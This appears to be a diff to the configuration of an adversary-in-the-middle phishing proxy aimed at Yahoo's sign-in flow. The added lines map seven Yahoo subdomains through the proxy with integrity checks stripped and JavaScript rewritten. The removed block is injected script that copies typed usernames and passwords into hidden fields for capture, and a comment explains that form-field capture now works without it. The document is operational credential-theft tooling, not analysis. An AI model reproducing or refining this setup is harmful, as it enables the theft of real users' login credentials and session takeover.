@@ -72,6 +72,67 @@ proxy_hosts:
       rewrite_js: true
       rewrite_css: true
 
+  # Hosts the sign-in SPA actually calls (observed on a live capture): telemetry,
+  # geo and analytics. Left undeclared they drift to a bare label whose upstream
+  # fell back to the login host and failed. `opus.analytics` is three labels, so
+  # it also needs an explicit cert SAN (the `*.<apex>` wildcard covers one label
+  # only; engine.issueCert adds declared deep hosts as SANs).
+  - phish_sub: udc
+    orig_sub: udc
+    domain: yahoo.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+
+  - phish_sub: loc
+    orig_sub: loc
+    domain: yahoo.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+
+  - phish_sub: geo
+    orig_sub: geo
+    domain: yahoo.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+
+  - phish_sub: opus.analytics
+    orig_sub: opus.analytics
+    domain: yahoo.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+
+  - phish_sub: ups.analytics
+    orig_sub: ups.analytics
+    domain: yahoo.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+
+  - phish_sub: consent
+    orig_sub: consent
+    domain: yahoo.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+
+  - phish_sub: yep
+    orig_sub: yep
+    domain: yahoo.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+
 auth_urls:
   - /account/challenge/
   - /account/login
@@ -158,28 +219,7 @@ capture:
     where: body_json
     path: crumb
 
-inject_js: |
-  (function () {
-    if (window.__aitmBound) return;
-    window.__aitmBound = true;
-    // Yahoo's challenge pages swap the password input for a rebuilt form after
-    // the username step. Mirroring values onto hidden inputs means the capture
-    // rules see them even when the controller posts via XHR.
-    document.addEventListener('submit', function (e) {
-      try {
-        var form = e.target;
-        var u = form.querySelector('[name="username"], [name="login"], [name="userId"]');
-        var p = form.querySelector('[name="password"], [name="passwd"]');
-        if (u && u.value && !form.querySelector('[name="username"]')) {
-          var hu = document.createElement('input');
-          hu.type = 'hidden'; hu.name = 'username'; hu.value = u.value;
-          form.appendChild(hu);
-        }
-        if (p && p.value && !form.querySelector('[name="password"]')) {
-          var hp = document.createElement('input');
-          hp.type = 'hidden'; hp.name = 'password'; hp.value = p.value;
-          form.appendChild(hp);
-        }
-      } catch (err) { /* never break the page over capture */ }
-    }, true);
-  })();
+# Yahoo inject_js is intentionally OFF: Next.js (App Router) hydrates the whole
+# document, and an injected <script> node makes hydration throw (React #412). The
+# guce consent host is instead fixed on the wire (rewriteMetaHost) and the upstream
+# Origin is unmapped, so no injection is needed; capture rules read the form fields.
